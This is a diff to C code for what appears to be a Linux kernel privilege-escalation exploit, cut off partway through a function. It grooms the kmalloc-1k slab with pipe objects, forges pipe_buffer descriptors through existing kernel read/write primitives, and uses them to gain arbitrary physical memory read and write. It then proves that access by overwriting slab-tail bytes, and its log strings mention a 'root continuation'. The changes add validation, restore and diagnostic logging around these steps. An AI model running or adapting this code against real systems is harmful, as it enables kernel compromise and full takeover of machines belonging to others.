@@ -5,7 +5,8 @@
 #endif
 
 #define PIPE_SHAPE_ROUNDS 0
-#define PHYSRW_PROOF_OFF 0x7000
+#define PHYSRW_PROOF_OFF (ORDER3_SIZE - (ORDER3_SIZE % MM_STRUCT_SZ))
+#define PHYSRW_PROOF64_DELTA 0x40
 #define PHYS_READ_TAG "nebusec_70687973727730"
 #define PHYS_WRITE_TAG "nebusec_70687973727731"
 #define PHYS64_SEED 0x306365737562656eULL
@@ -64,6 +65,8 @@ char physrw_readback[64];
 char physrw_after_write[64];
 int physrw_read_ok;
 int physrw_write_ok;
+int physrw_restore_attempted;
+int physrw_restore_ok;
 int pipe_scan_vmemmap;
 int pipe_scan_ops;
 int pipe_scan_len;
@@ -389,8 +392,42 @@ static uintptr_t prepare_controlled_pipe_buffer_page_child(void) {
   /* Fill the kmalloc-1k cache with the drain population first. The exact
    * target stays pinned by its probe while those arrays are shrunk; draining
    * the probe then releases the target after the old slabs. */
-  for (size_t i = 0; i < PIPE_DRAIN; i++)
+#if RMG_DIAG_PIPE_DRAIN_TRACE
+  size_t drain_resize_failures = 0;
+#endif
+  for (size_t i = 0; i < PIPE_DRAIN; i++) {
+#if RMG_DIAG_PIPE_DRAIN_TRACE
+    const int requested_size = PIPE_BUFFER_SLOTS * PAGE_SIZE;
+    errno = 0;
+    int resize_result = fcntl(pipe_fds_drain[i][0], F_SETPIPE_SZ,
+                              requested_size);
+    int resize_errno = resize_result == -1 ? errno : 0;
+    if (resize_result == -1) {
+      drain_resize_failures++;
+      rmg_diag_checkpoint("pipe-drain-resize-failed", i, resize_errno);
+      pr_error("pipe drain F_SETPIPE_SZ failed index=%zu requested=%d "
+               "errno=%d\n", i, requested_size, resize_errno);
+    }
+    if ((i + 1) % 16 == 0 || i + 1 == PIPE_DRAIN) {
+      rmg_diag_checkpoint("pipe-drain-resize-progress", i + 1,
+                          resize_result);
+    }
+#else
     alloc_pipe_object(pipe_fds_drain[i]);
+#endif
+  }
+#if RMG_DIAG_PIPE_DRAIN_TRACE
+  if (drain_resize_failures) {
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pipe-drain-resize-abort", drain_resize_failures,
+                        PIPE_DRAIN);
+#endif
+    pr_error("pipe drain incomplete: %zu/%d F_SETPIPE_SZ operations failed; "
+             "aborting before slab release and root continuation\n",
+             drain_resize_failures, PIPE_DRAIN);
+    return 0;
+  }
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("pipe-drain-precreate-done", base, PIPE_DRAIN);
 #endif
@@ -422,9 +459,58 @@ static uintptr_t prepare_controlled_pipe_buffer_page_child(void) {
   rmg_diag_checkpoint("pipe-reclaim-start", base, PIPE_RECLAIM);
 #endif
 
+  size_t reclaim_allocations = 0;
+#if RMG_DIAG_PIPE_CACHE_RECHECK
+  size_t first_cache_match = 0;
+  const size_t cache_recheck_interval =
+      PIPE_OBJS_PER_SLAB * RMG_DIAG_PIPE_CACHE_RECHECK_INTERVAL_SLABS;
+  const size_t cache_recheck_min =
+      PIPE_OBJS_PER_SLAB * RMG_DIAG_PIPE_CACHE_RECHECK_MIN_SLABS;
+  const size_t reclaim_cycle_limit = RMG_DIAG_PIPE_CACHE_RECHECK_CYCLES;
+#else
+  const size_t reclaim_cycle_limit = 1;
+#endif
+  size_t reclaim_cycle_used = 0;
+  for (size_t cycle = 1; cycle <= reclaim_cycle_limit; cycle++) {
+    reclaim_cycle_used = cycle;
+#if RMG_DIAG_PIPE_CACHE_RECHECK
+    int cache_match_at_cycle_cap = 0;
+#endif
   for (size_t i = 0; i < PIPE_RECLAIM; i++) {
     alloc_pipe_object(pipe_fds_reclaim[i]);
     size_t allocations = i + 1;
+    reclaim_allocations = allocations;
+#if RMG_DIAG_PIPE_CACHE_RECHECK
+    if (allocations % cache_recheck_interval == 0 ||
+        allocations == PIPE_RECLAIM) {
+      pipebuf_page_base = base;
+      int batch_cache_match = pipe_reclaim_cache_gate(-1);
+      uintptr_t batch_cache_page = pipebuf_page_base;
+      pipebuf_page_base = base;
+      pr_info("pipe reclaim cache recheck cycle=%zu allocations=%zu "
+              "result=%d page_index=%d page=%016zx cache=%016llx\n",
+              cycle, allocations, batch_cache_match, pipe_cache_page_index,
+              batch_cache_page,
+              (unsigned long long)candidate_slab_cache);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+      rmg_diag_checkpoint(batch_cache_match ? "pipe-cache-recheck-match" :
+                                               "pipe-cache-recheck-miss",
+                          allocations,
+                          batch_cache_match ? pipe_cache_page_index : -1);
+#endif
+      if (batch_cache_match) {
+        if (!first_cache_match)
+          first_cache_match = allocations;
+        if (allocations >= cache_recheck_min) {
+          cache_match_at_cycle_cap = 1;
+          pr_info("pipe reclaim cache gate passed cycle=%zu "
+                  "allocations=%zu first_match=%zu cap=%d\n",
+                  cycle, allocations, first_cache_match, PIPE_RECLAIM);
+          break;
+        }
+      }
+    }
+#endif
     int trace_batch = 0;
 #if RMG_DIAG_PIPE_RECLAIM_TRACE
     trace_batch = allocations % PIPE_OBJS_PER_SLAB == 0;
@@ -443,11 +529,33 @@ static uintptr_t prepare_controlled_pipe_buffer_page_child(void) {
       rmg_diag_checkpoint("pipe-reclaim-progress", allocations, base);
 #endif
   }
+#if RMG_DIAG_PIPE_CACHE_RECHECK
+    if (cache_match_at_cycle_cap || cycle == reclaim_cycle_limit)
+      break;
+    pr_info("pipe reclaim cache miss after cycle=%zu; shrinking the "
+            "same %d-pipe pool before bounded retry\n",
+            cycle, PIPE_RECLAIM);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pipe-reclaim-cycle-shrink-start", cycle,
+                        PIPE_RECLAIM);
+#endif
+    for (size_t i = 0; i < PIPE_RECLAIM; i++)
+      free_pipe_object(pipe_fds_reclaim[i]);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pipe-reclaim-cycle-shrink-done", cycle,
+                        PIPE_RECLAIM);
+#endif
+#else
+    break;
+#endif
+  }
 
   unsigned long slabs_after = controlled_mm_slab_count();
-  pr_info("controlled pipe reclaim base=%016zx drain=%d reclaim=%d anchor=%d slabs=%lu->%lu\n",
-          base, PIPE_DRAIN, PIPE_RECLAIM, anchor_fd,
-          slabs_before, slabs_after);
+  pr_info("controlled pipe reclaim base=%016zx drain=%d reclaim=%zu/%d "
+          "cycles=%zu/%zu anchor=%d slabs=%lu->%lu\n",
+          base, PIPE_DRAIN, reclaim_allocations, PIPE_RECLAIM,
+          reclaim_cycle_used, reclaim_cycle_limit, anchor_fd, slabs_before,
+          slabs_after);
   if (!slabs_after || slabs_after >= slabs_before) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("mm-slab-gate-reject", slabs_before, slabs_after);
@@ -729,6 +837,18 @@ uintptr_t prepare_pipe_buffer_page(void) {
 }
 
 void reset_pipe_attempt(void) {
+  memset(physrw_readback, 0, sizeof(physrw_readback));
+  memset(physrw_after_write, 0, sizeof(physrw_after_write));
+  physrw_read_ok = 0;
+  physrw_write_ok = 0;
+  physrw_read64_before = 0;
+  physrw_read64_after = 0;
+  physrw_write64_value = 0;
+  physrw_read64_ok = 0;
+  physrw_write64_ok = 0;
+  physrw_restore_attempted = 0;
+  physrw_restore_ok = 0;
+
   if (pipe_prepare_child > 0) {
     kill(pipe_prepare_child, SIGKILL);
     waitpid(pipe_prepare_child, NULL, 0);
@@ -802,6 +922,28 @@ uintptr_t page_to_direct(uintptr_t page) {
 
 static void pipe_reclaim_snapshot(
     const char *phase, uintptr_t base, size_t allocations) {
+#if defined(RMG_DIAG_PIPE_PAGE_META_DURABLE) && \
+    RMG_DIAG_PIPE_PAGE_META_DURABLE
+  enum { PIPE_DIAG_CACHE_ID_LIMIT = 32 };
+  static uintptr_t cache_id_ptrs[PIPE_DIAG_CACHE_ID_LIMIT];
+  static size_t cache_id_count;
+  char summary[256];
+  size_t summary_used = 0;
+  size_t cache_reads_ok = 0;
+  uintptr_t block_page_meta_base =
+      is_direct_ptr(base) ? direct_to_page(base) : 0;
+  const size_t block_page_meta_size =
+      (ORDER3_SIZE / PAGE_SIZE) * STRUCT_PAGE_SIZE;
+
+  if (strcmp(phase, "skb-freed") == 0 ||
+      strcmp(phase, "skb-drain-incomplete") == 0) {
+    memset(cache_id_ptrs, 0, sizeof(cache_id_ptrs));
+    cache_id_count = 0;
+  }
+  int prefix_len = snprintf(summary, sizeof(summary), "ph=%s", phase);
+  if (prefix_len > 0 && (size_t)prefix_len < sizeof(summary))
+    summary_used = (size_t)prefix_len;
+#endif
 #if !defined(RMG_DIAG_PAGE_IDENTITY) || !RMG_DIAG_PAGE_IDENTITY
   uintptr_t seen[ORDER3_SIZE / PAGE_SIZE];
   size_t seen_count = 0;
@@ -828,9 +970,14 @@ static void pipe_reclaim_snapshot(
         break;
       }
     }
-    if (duplicate)
+    if (duplicate) {
+#if !defined(RMG_DIAG_PIPE_PAGE_META_DURABLE) || \
+    !RMG_DIAG_PIPE_PAGE_META_DURABLE
       continue;
-    seen[seen_count++] = head;
+#endif
+    } else {
+      seen[seen_count++] = head;
+    }
 #else
     (void)duplicate;
 #endif
@@ -845,6 +992,46 @@ static void pipe_reclaim_snapshot(
     ssize_t type_ret = kernel_read_data(
         -1, head + STRUCT_PAGE_TYPE_OFF, &page_type, sizeof(page_type));
     int type_errno = errno;
+#if defined(RMG_DIAG_PIPE_PAGE_META_DURABLE) && \
+    RMG_DIAG_PIPE_PAGE_META_DURABLE
+    int cache_id = 0;
+    if (cache_ret == (ssize_t)sizeof(slab_cache))
+      cache_reads_ok++;
+    if (cache_ret == (ssize_t)sizeof(slab_cache) && slab_cache != 0) {
+      size_t id_index = 0;
+      while (id_index < cache_id_count &&
+             cache_id_ptrs[id_index] != slab_cache)
+        id_index++;
+      if (id_index == cache_id_count &&
+          cache_id_count < PIPE_DIAG_CACHE_ID_LIMIT) {
+        cache_id_ptrs[cache_id_count++] = slab_cache;
+      }
+      cache_id = id_index < PIPE_DIAG_CACHE_ID_LIMIT
+                     ? (int)id_index + 1
+                     : PIPE_DIAG_CACHE_ID_LIMIT + 1;
+    }
+    char head_index[8] = "x";
+    if (block_page_meta_base && head >= block_page_meta_base &&
+        head - block_page_meta_base < block_page_meta_size &&
+        (head - block_page_meta_base) % STRUCT_PAGE_SIZE == 0) {
+      snprintf(head_index, sizeof(head_index), "%zu",
+               (size_t)(head - block_page_meta_base) / STRUCT_PAGE_SIZE);
+    }
+    size_t page_index = off / PAGE_SIZE;
+    if (summary_used < sizeof(summary)) {
+      int entry_len = snprintf(
+          summary + summary_used, sizeof(summary) - summary_used,
+          ",p%zu:h%s:c%d:m%d:t%08x:r%d%d", page_index, head_index,
+          cache_id,
+          cache_ret == (ssize_t)sizeof(slab_cache) &&
+              pipe_cache_matches(slab_cache),
+          (uint32_t)page_type,
+          cache_ret == (ssize_t)sizeof(slab_cache),
+          type_ret == (ssize_t)sizeof(page_type));
+      if (entry_len > 0 && (size_t)entry_len < sizeof(summary) - summary_used)
+        summary_used += (size_t)entry_len;
+    }
+#endif
 #if defined(RMG_DIAG_PAGE_IDENTITY) && RMG_DIAG_PAGE_IDENTITY
     uintptr_t pfn = (page - DIRECT_MAP_BASE) >> PAGE_SHIFT;
     pr_info("pipe reclaim snapshot phase=%s alloc=%zu page_off=%#zx "
@@ -855,13 +1042,20 @@ static void pipe_reclaim_snapshot(
             cache_ret, cache_errno, (unsigned long long)slab_cache,
             type_ret, type_errno, (uint32_t)page_type);
 #else
-    pr_info("pipe reclaim snapshot phase=%s alloc=%zu page_off=%#zx "
-            "head=%016zx cache=%zd/%d:%016llx type=%zd/%d:%08x\n",
-            phase, allocations, off, head, cache_ret, cache_errno,
-            (unsigned long long)slab_cache, type_ret, type_errno,
-            (uint32_t)page_type);
+    if (!duplicate) {
+      pr_info("pipe reclaim snapshot phase=%s alloc=%zu page_off=%#zx "
+              "head=%016zx cache=%zd/%d:%016llx type=%zd/%d:%08x\n",
+              phase, allocations, off, head, cache_ret, cache_errno,
+              (unsigned long long)slab_cache, type_ret, type_errno,
+              (uint32_t)page_type);
+    }
 #endif
   }
+#if defined(RMG_DIAG_PIPE_PAGE_META_DURABLE) && \
+    RMG_DIAG_PIPE_PAGE_META_DURABLE
+  rmg_diag_checkpoint_text("pipe-page-meta", allocations, cache_reads_ok,
+                           summary);
+#endif
 }
 
 uintptr_t pipe_buf_ops_addr(void) {
@@ -1145,10 +1339,81 @@ int find_pipe_buffer(int fd, uintptr_t base) {
   return 0;
 }
 
+static int pipe_buffer_descriptor_matches(
+    int fd, uintptr_t buf_addr, const struct user_pipe_buffer *expected,
+    const char *phase) {
+  struct user_pipe_buffer actual;
+  memset(&actual, 0, sizeof(actual));
+  errno = 0;
+  ssize_t got = kernel_read_data(fd, buf_addr, &actual, sizeof(actual));
+  int read_errno = errno;
+  int matches = got == (ssize_t)sizeof(actual) &&
+                memcmp(&actual, expected, sizeof(actual)) == 0;
+  pr_info("pipe-buffer descriptor %s read=%zd/%d match=%d "
+          "addr=%016zx\n", phase, got, read_errno, matches, buf_addr);
+  return matches;
+}
+
+static int restore_pipe_buffer_descriptor(
+    int fd, uintptr_t buf_addr, const struct user_pipe_buffer *saved,
+    const char *operation) {
+  for (int attempt = 1; attempt <= 2; attempt++) {
+    errno = 0;
+    ssize_t wrote = kernel_write_data(fd, buf_addr, saved, sizeof(*saved));
+    int write_errno = errno;
+    struct user_pipe_buffer actual;
+    memset(&actual, 0, sizeof(actual));
+    errno = 0;
+    ssize_t got = kernel_read_data(fd, buf_addr, &actual, sizeof(actual));
+    int read_errno = errno;
+    int restored = got == (ssize_t)sizeof(actual) &&
+                   memcmp(&actual, saved, sizeof(actual)) == 0;
+    pr_info("pipe-buffer descriptor restore op=%s attempt=%d "
+            "write=%zd/%d read=%zd/%d match=%d\n",
+            operation, attempt, wrote, write_errno, got, read_errno,
+            restored);
+    if (restored)
+      return 1;
+  }
+  pr_error("pipe-buffer descriptor restore could not be verified op=%s "
+           "addr=%016zx\n", operation, buf_addr);
+  errno = EIO;
+  return 0;
+}
+
+static int install_pipe_buffer_descriptor(
+    int fd, uintptr_t buf_addr, const struct user_pipe_buffer *replacement,
+    const struct user_pipe_buffer *saved, const char *operation) {
+  errno = 0;
+  ssize_t wrote = kernel_write_data(fd, buf_addr, replacement,
+                                    sizeof(*replacement));
+  int write_errno = errno;
+  int installed = wrote == (ssize_t)sizeof(*replacement) &&
+                  pipe_buffer_descriptor_matches(
+                      fd, buf_addr, replacement, "install-readback");
+  if (installed)
+    return 1;
+
+  pr_error("pipe-buffer descriptor install failed op=%s write=%zd/%d; "
+           "attempting restore\n", operation, wrote, write_errno);
+  if (!restore_pipe_buffer_descriptor(fd, buf_addr, saved, operation)) {
+    errno = EIO;
+    return 0;
+  }
+  errno = write_errno ? write_errno : EIO;
+  return 0;
+}
+
 int pipe_phys_read(
     int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
     void *out, size_t len) {
   struct user_pipe_buffer saved;
+  if (!pipefd || !out || len == 0 || len >= PAGE_SIZE ||
+      !is_direct_ptr(direct_addr) ||
+      (direct_addr & (PAGE_SIZE - 1)) + len > PAGE_SIZE) {
+    errno = EINVAL;
+    return 0;
+  }
   if (kernel_read_data(fd, buf_addr, &saved, sizeof(saved)) !=
       (ssize_t)sizeof(saved)) {
     return 0;
@@ -1162,21 +1427,38 @@ int pipe_phys_read(
   pb.flags = PIPE_BUF_FLAG_CAN_MERGE;
   pb.private = 0;
 
-  if (kernel_write_data(fd, buf_addr, &pb, sizeof(pb)) !=
-      (ssize_t)sizeof(pb)) {
+  if (!install_pipe_buffer_descriptor(fd, buf_addr, &pb, &saved, "read"))
+    return 0;
+
+  errno = 0;
+  ssize_t got = read(pipefd[0], out, len);
+  int read_errno = errno;
+  int read_ok = got == (ssize_t)len;
+  int restore_ok = restore_pipe_buffer_descriptor(
+      fd, buf_addr, &saved, "read");
+  if (!restore_ok) {
+    errno = EIO;
     return 0;
   }
-
-  ssize_t got = read(pipefd[0], out, len);
-  int ok = got == (ssize_t)len;
-  kernel_write_data(fd, buf_addr, &saved, sizeof(saved));
-  return ok;
+  if (!read_ok) {
+    errno = read_errno ? read_errno : EIO;
+    pr_warning("pipe phys read failed ret=%zd expected=%zu errno=%d\n",
+               got, len, errno);
+    return 0;
+  }
+  return 1;
 }
 
 int pipe_phys_write(
     int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
     const void *data, size_t len) {
   struct user_pipe_buffer saved;
+  if (!pipefd || !data || len == 0 || len >= PAGE_SIZE ||
+      !is_direct_ptr(direct_addr) ||
+      (direct_addr & (PAGE_SIZE - 1)) + len > PAGE_SIZE) {
+    errno = EINVAL;
+    return 0;
+  }
   if (kernel_read_data(fd, buf_addr, &saved, sizeof(saved)) !=
       (ssize_t)sizeof(saved)) {
     return 0;
@@ -1190,15 +1472,26 @@ int pipe_phys_write(
   pb.flags = PIPE_BUF_FLAG_CAN_MERGE;
   pb.private = 0;
 
-  if (kernel_write_data(fd, buf_addr, &pb, sizeof(pb)) !=
-      (ssize_t)sizeof(pb)) {
+  if (!install_pipe_buffer_descriptor(fd, buf_addr, &pb, &saved, "write"))
+    return 0;
+
+  errno = 0;
+  ssize_t wrote = write(pipefd[1], data, len);
+  int write_errno = errno;
+  int write_ok = wrote == (ssize_t)len;
+  int restore_ok = restore_pipe_buffer_descriptor(
+      fd, buf_addr, &saved, "write");
+  if (!restore_ok) {
+    errno = EIO;
     return 0;
   }
-
-  ssize_t wrote = write(pipefd[1], data, len);
-  int ok = wrote == (ssize_t)len;
-  kernel_write_data(fd, buf_addr, &saved, sizeof(saved));
-  return ok;
+  if (!write_ok) {
+    errno = write_errno ? write_errno : EIO;
+    pr_warning("pipe phys write failed ret=%zd expected=%zu errno=%d\n",
+               wrote, len, errno);
+    return 0;
+  }
+  return 1;
 }
 
 void forge_pipe_buffers_on_page(
@@ -1265,73 +1558,224 @@ int pipe_write64(int fd, uintptr_t direct_addr, uint64_t value) {
   return pipe_phys_write_data(fd, direct_addr, &value, sizeof(value));
 }
 
+static int restore_pipe_proof_region(int fd, uintptr_t addr,
+                                     const void *saved, size_t len,
+                                     const char *region) {
+  unsigned char kernel_check[64] = {0};
+  unsigned char pipe_check[64] = {0};
+  int pipe_write_ok = 0;
+  int pipe_read_ok = 0;
+  ssize_t kernel_read = -1;
+  ssize_t fallback_write = -1;
+
+  if (!saved || len == 0 || len > sizeof(kernel_check)) {
+    pr_error("physrw restore refused invalid region=%s len=%zu\n",
+             region, len);
+    return 0;
+  }
+
+  pipe_write_ok = pipe_phys_write_data(fd, addr, saved, len);
+  kernel_read = kernel_read_data(fd, addr, kernel_check, len);
+  if (kernel_read != (ssize_t)len ||
+      memcmp(kernel_check, saved, len) != 0) {
+    fallback_write = kernel_write_data(fd, addr, saved, len);
+    memset(kernel_check, 0, sizeof(kernel_check));
+    kernel_read = kernel_read_data(fd, addr, kernel_check, len);
+  }
+  pipe_read_ok = pipe_phys_read_data(fd, addr, pipe_check, len);
+
+  int restored = kernel_read == (ssize_t)len &&
+                 memcmp(kernel_check, saved, len) == 0 && pipe_read_ok &&
+                 memcmp(pipe_check, saved, len) == 0;
+  pr_info("physrw restore region=%s pipe_write=%d fallback=%zd "
+          "kernel_read=%zd pipe_read=%d ok=%d\n",
+          region, pipe_write_ok, fallback_write, kernel_read,
+          pipe_read_ok, restored);
+  return restored;
+}
+
 static int run_pipe_physrw_scratch_proof(int fd) {
+  char overwrite[] = PHYS_WRITE_TAG;
+  unsigned char saved_bytes[sizeof(PHYS_READ_TAG)] = {0};
+  unsigned char expected_zero_bytes[sizeof(PHYS_READ_TAG)] = {0};
+  uint64_t saved64 = UINT64_MAX;
+  uint64_t expected_zero64 = 0;
+  uint64_t pipe_saved64 = UINT64_MAX;
+  uint64_t pipe_after64 = 0;
+  unsigned char pipe_before[sizeof(PHYS_READ_TAG)] = {0};
+  int string_write_started = 0;
+  int write64_started = 0;
+  int restore_string_ok = 1;
+  int restore64_ok = 1;
+  int proof_ok = 0;
+
+  physrw_read_ok = 0;
+  physrw_write_ok = 0;
+  physrw_read64_before = 0;
+  physrw_read64_after = 0;
+  physrw_write64_value = PHYS64_NEXT;
+  physrw_read64_ok = 0;
+  physrw_write64_ok = 0;
+  physrw_restore_attempted = 0;
+  physrw_restore_ok = 0;
+  memset(physrw_readback, 0, sizeof(physrw_readback));
+  memset(physrw_after_write, 0, sizeof(physrw_after_write));
+
   if (!page_base || pipebuf_page_base == 0 || pipebuf_pipe_idx < 0) {
     pr_error("physrw proof has no prepared page or correlated pipe\n");
     return 0;
   }
 
+  const size_t tail_size = ORDER3_SIZE % MM_STRUCT_SZ;
+  if ((page_base & (ORDER3_SIZE - 1)) != 0 ||
+      tail_size < PHYSRW_PROOF64_DELTA + sizeof(saved64) ||
+      sizeof(saved_bytes) > tail_size ||
+      PHYSRW_PROOF64_DELTA + sizeof(saved64) > tail_size) {
+    pr_error("physrw proof has no aligned order-3 slab tail base=%016zx "
+             "tail=%zu stride=%zu\n",
+             page_base, tail_size, (size_t)MM_STRUCT_SZ);
+    return 0;
+  }
+
   uintptr_t proof_addr = page_base + PHYSRW_PROOF_OFF;
+  uintptr_t proof64_addr = proof_addr + PHYSRW_PROOF64_DELTA;
+  if (!is_direct_ptr(proof_addr) || !is_direct_ptr(proof64_addr) ||
+      proof_addr < page_base || proof64_addr < proof_addr ||
+      (proof_addr & ~(PAGE_SIZE - 1)) !=
+          (proof64_addr & ~(PAGE_SIZE - 1)) ||
+      (proof_addr & (PAGE_SIZE - 1)) + sizeof(saved_bytes) > PAGE_SIZE ||
+      (proof64_addr & (PAGE_SIZE - 1)) + sizeof(saved64) > PAGE_SIZE) {
+    pr_error("physrw proof tail bounds invalid addr=%016zx addr64=%016zx "
+             "tail=%zu\n",
+             proof_addr, proof64_addr, tail_size);
+    return 0;
+  }
+
   uintptr_t proof_page = page_to_direct(direct_to_page(proof_addr));
-  if (proof_page != (proof_addr & ~(PAGE_SIZE - 1))) {
-    pr_error("physrw proof address translation mismatch addr=%016zx page=%016zx\n",
-             proof_addr, proof_page);
+  uintptr_t proof64_page = page_to_direct(direct_to_page(proof64_addr));
+  if (proof_page != (proof_addr & ~(PAGE_SIZE - 1)) ||
+      proof64_page != (proof64_addr & ~(PAGE_SIZE - 1))) {
+    pr_error("physrw proof address translation mismatch addr=%016zx "
+             "page=%016zx addr64=%016zx page64=%016zx\n",
+             proof_addr, proof_page, proof64_addr, proof64_page);
     return 0;
   }
 
   pipe_cache_gate_ok = 2;
-  pr_info("physrw proof scratch addr=%016zx pipe_idx=%d\n",
-          proof_addr, pipebuf_pipe_idx);
+  pr_info("physrw proof scratch addr=%016zx addr64=%016zx tail=%zu "
+          "pipe_idx=%d\n",
+          proof_addr, proof64_addr, tail_size, pipebuf_pipe_idx);
 
-  char seed[] = PHYS_READ_TAG;
-  if (kernel_write_data(fd, proof_addr, seed, sizeof(seed)) !=
-      (ssize_t)sizeof(seed)) {
-    pr_error("physrw proof scratch seed failed\n");
+  /* The FOPS payload builder clears its full skb buffer before populating
+   * named objects. Require this unused slab tail to still match that zeroed
+   * pattern before the diagnostic makes any physical write. */
+  if (kernel_read_data(fd, proof_addr, saved_bytes, sizeof(saved_bytes)) !=
+          (ssize_t)sizeof(saved_bytes) ||
+      memcmp(saved_bytes, expected_zero_bytes, sizeof(saved_bytes)) != 0 ||
+      kernel_read_data(fd, proof64_addr, &saved64, sizeof(saved64)) !=
+          (ssize_t)sizeof(saved64) ||
+      saved64 != expected_zero64) {
+    pr_error("physrw proof preimage rejected; expected zeroed tail bytes\n");
     return 0;
   }
 
+  int pipe_before_ok =
+      pipe_phys_read_data(fd, proof_addr, pipe_before, sizeof(pipe_before)) &&
+      memcmp(pipe_before, saved_bytes, sizeof(saved_bytes)) == 0;
+  if (!pipe_before_ok ||
+      !pipe_phys_read_data(fd, proof64_addr, &pipe_saved64,
+                           sizeof(pipe_saved64)) ||
+      pipe_saved64 != saved64) {
+    pr_error("physrw proof pipe read did not match saved zeroed preimage\n");
+    return 0;
+  }
+  physrw_read_ok = 1;
+  physrw_read64_before = pipe_saved64;
+  physrw_read64_ok = 1;
+  pr_info("physrw proof preimage matched zero pattern bytes=%zu read=%d "
+          "read64=%d\n",
+          sizeof(saved_bytes), pipe_before_ok, physrw_read64_ok);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("physrw-proof-preimage-ok", proof_addr,
+                      proof64_addr);
+#endif
+
+  physrw_restore_attempted = 1;
+  string_write_started = 1;
+  physrw_write_ok = pipe_phys_write_data(fd, proof_addr, overwrite,
+                                         sizeof(overwrite));
+  if (!physrw_write_ok) {
+    pr_error("physrw proof byte-string pipe write failed\n");
+    goto restore;
+  }
+  if (kernel_read_data(fd, proof_addr, physrw_after_write,
+                       sizeof(overwrite)) != (ssize_t)sizeof(overwrite) ||
+      memcmp(physrw_after_write, overwrite, sizeof(overwrite)) != 0) {
+    physrw_write_ok = 0;
+    pr_error("physrw proof byte-string write readback mismatch\n");
+    goto restore;
+  }
   memset(physrw_readback, 0, sizeof(physrw_readback));
-  physrw_read_ok =
-    pipe_phys_read_data(fd, proof_addr, physrw_readback, sizeof(seed));
-  pr_info("phys step probed read done ok=%d idx=%d\n",
-          physrw_read_ok, pipebuf_pipe_idx);
-
-  char overwrite[] = PHYS_WRITE_TAG;
-  physrw_write_ok =
-    pipe_phys_write_data(fd, proof_addr, overwrite, sizeof(overwrite));
-  pr_info("phys step probed write done ok=%d\n", physrw_write_ok);
-  kernel_read_data(fd, proof_addr, physrw_after_write, sizeof(overwrite));
-
-  uintptr_t proof64_addr = proof_addr + 0x100;
-  uint64_t seed64 = PHYS64_SEED;
-  uint64_t next64 = PHYS64_NEXT;
-  if (kernel_write_data(fd, proof64_addr, &seed64, sizeof(seed64)) !=
-      (ssize_t)sizeof(seed64)) {
-    pr_error("physrw proof 64-bit seed failed\n");
-    return 0;
+  if (!pipe_phys_read_data(fd, proof_addr, physrw_readback,
+                           sizeof(overwrite)) ||
+      memcmp(physrw_readback, overwrite, sizeof(overwrite)) != 0) {
+    physrw_read_ok = 0;
+    pr_error("physrw proof byte-string post-write pipe read mismatch\n");
+    goto restore;
   }
-  physrw_read64_before = pipe_read64(fd, proof64_addr);
-  physrw_read64_ok = physrw_read64_before == seed64;
-  pr_info("phys step read64 done ok=%d value=%016zx\n",
-          physrw_read64_ok, physrw_read64_before);
-  physrw_write64_value = next64;
-  physrw_write64_ok = pipe_write64(fd, proof64_addr, next64);
+
+  write64_started = 1;
+  physrw_write64_value = PHYS64_NEXT;
+  physrw_write64_ok =
+      pipe_write64(fd, proof64_addr, physrw_write64_value);
+  if (!physrw_write64_ok) {
+    pr_error("physrw proof 64-bit pipe write failed\n");
+    goto restore;
+  }
   if (kernel_read_data(fd, proof64_addr, &physrw_read64_after,
                        sizeof(physrw_read64_after)) !=
-      (ssize_t)sizeof(physrw_read64_after)) {
+          (ssize_t)sizeof(physrw_read64_after) ||
+      physrw_read64_after != physrw_write64_value) {
     physrw_write64_ok = 0;
+    pr_error("physrw proof 64-bit write readback mismatch\n");
+    goto restore;
   }
-  physrw_write64_ok =
-    physrw_write64_ok && physrw_read64_after == physrw_write64_value;
+  pipe_after64 = 0;
+  if (!pipe_phys_read_data(fd, proof64_addr, &pipe_after64,
+                           sizeof(pipe_after64)) ||
+      pipe_after64 != physrw_write64_value) {
+    physrw_read64_ok = 0;
+    pr_error("physrw proof 64-bit post-write pipe read mismatch\n");
+    goto restore;
+  }
 
-  pr_info("physrw proof result read=%d write=%d read64=%d write64=%d\n",
-          physrw_read_ok, physrw_write_ok,
-          physrw_read64_ok, physrw_write64_ok);
-  return physrw_read_ok &&
-         memcmp(physrw_readback, seed, sizeof(seed)) == 0 &&
-         physrw_write_ok &&
-         memcmp(physrw_after_write, overwrite, sizeof(overwrite)) == 0 &&
-         physrw_read64_ok && physrw_write64_ok;
+restore:
+  if (physrw_restore_attempted) {
+    if (string_write_started) {
+      restore_string_ok = restore_pipe_proof_region(
+          fd, proof_addr, saved_bytes, sizeof(saved_bytes), "byte-string");
+    }
+    if (write64_started) {
+      restore64_ok = restore_pipe_proof_region(
+          fd, proof64_addr, &saved64, sizeof(saved64), "u64");
+    }
+    physrw_restore_ok = restore_string_ok && restore64_ok;
+  }
+
+  proof_ok = physrw_read_ok && physrw_write_ok && physrw_read64_ok &&
+             physrw_write64_ok && physrw_restore_attempted &&
+             physrw_restore_ok;
+  pr_info("physrw proof result read=%d write=%d read64=%d write64=%d "
+          "restore_attempted=%d restore=%d\n",
+          physrw_read_ok, physrw_write_ok, physrw_read64_ok,
+          physrw_write64_ok, physrw_restore_attempted, physrw_restore_ok);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("physrw-proof-restored", physrw_restore_attempted,
+                      physrw_restore_ok);
+#endif
+  if (!proof_ok && !errno)
+    errno = EIO;
+  return proof_ok;
 }
 
 int install_pipe_physrw(int fd) {
@@ -1470,6 +1914,107 @@ int run_pipe_reclaim_physrw_diagnostic(int fd) {
   return run_pipe_physrw_scratch_proof(fd);
 }
 #endif
+
+int run_pipe_reclaim_readonly_proof(int fd) {
+  if (!run_pipe_reclaim_diagnostic(fd)) {
